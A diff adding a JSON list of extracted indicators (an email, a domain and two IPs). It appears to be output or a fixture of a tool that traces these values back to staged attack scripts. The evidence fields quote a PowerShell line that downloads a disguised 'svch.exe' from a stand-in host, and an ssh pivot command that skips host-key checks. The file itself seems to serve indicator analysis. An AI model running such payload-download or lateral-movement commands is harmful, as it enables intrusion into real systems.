@@ -1,0 +1,42 @@
+[
+  {
+    "kind": "email",
+    "value": "helpdesk@corp.example",
+    "origin": "prior",
+    "from": null,
+    "scope": null,
+    "count": 1,
+    "scripts": "20261105_090000_step01_stage.ps1:3",
+    "evidence": "$notify = \"helpdesk@corp.example\" (20261105_090000_step01_stage.ps1:3)"
+  },
+  {
+    "kind": "device",
+    "value": "corp.example",
+    "origin": "prior",
+    "from": null,
+    "scope": null,
+    "count": 1,
+    "scripts": "20261105_090000_step01_stage.ps1:3",
+    "evidence": "$notify = \"helpdesk@corp.example\" (20261105_090000_step01_stage.ps1:3)"
+  },
+  {
+    "kind": "ip",
+    "value": "192.0.2.30",
+    "origin": "prior",
+    "from": null,
+    "scope": "public",
+    "count": 1,
+    "scripts": "20261105_091000_step02_pivot.sh:5",
+    "evidence": "ssh -v -o StrictHostKeyChecking=no backup@192.0.2.30 'id' 2> /dev/shm/r/ssh_20261105_092000.txt (20261105_091000_step02_pivot.sh:5)"
+  },
+  {
+    "kind": "ip",
+    "value": "198.51.100.20",
+    "origin": "prior",
+    "from": null,
+    "scope": "public",
+    "count": 1,
+    "scripts": "20261105_090000_step01_stage.ps1:4",
+    "evidence": "Invoke-WebRequest -Uri \"http://198.51.100.20/u/svch.exe\" -OutFile \"$d\\svch.exe\" (20261105_090000_step01_stage.ps1:4)"
+  }
+]
